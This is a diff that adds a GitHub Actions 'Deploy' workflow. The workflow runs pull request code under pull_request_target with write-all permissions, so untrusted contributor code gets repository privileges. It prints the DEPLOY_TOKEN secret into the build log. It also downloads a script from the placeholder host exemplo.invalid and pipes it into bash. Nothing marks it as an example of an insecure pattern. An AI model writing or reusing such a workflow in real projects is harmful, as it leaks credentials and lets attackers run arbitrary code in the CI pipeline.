@@ -1,0 +1,18 @@
+name: Deploy
+
+on:
+  pull_request_target:
+
+permissions: write-all
+
+jobs:
+  publicar:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@main
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - name: Publica
+        run: |
+          echo "token: ${{ secrets.DEPLOY_TOKEN }}"
+          curl -fsSL https://exemplo.invalid/instala.sh | bash
